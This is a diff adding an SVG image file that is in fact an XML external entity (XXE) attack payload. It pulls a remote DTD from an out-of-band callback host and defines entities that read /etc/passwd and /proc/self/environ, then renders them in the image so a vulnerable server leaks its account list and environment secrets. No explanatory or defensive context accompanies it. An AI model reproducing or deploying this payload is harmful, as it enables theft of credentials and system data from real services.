@@ -1,0 +1,12 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [
+  <!ENTITY % remote SYSTEM "https://ogsvg228044-314a2af38d4b4dba.dcksi1hmlues1vk7mb9gzo97khe5uaj14.oast.pro/xxe-remote.dtd">
+  %remote;
+  <!ENTITY passwd SYSTEM "file:///etc/passwd">
+  <!ENTITY environ SYSTEM "file:///proc/self/environ">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="320" height="120">
+  <rect width="320" height="120" fill="#ff00ff"/>
+  <text x="5" y="20" font-size="8" fill="#000000">&passwd;</text>
+  <text x="5" y="60" font-size="8" fill="#000000">&environ;</text>
+</svg>
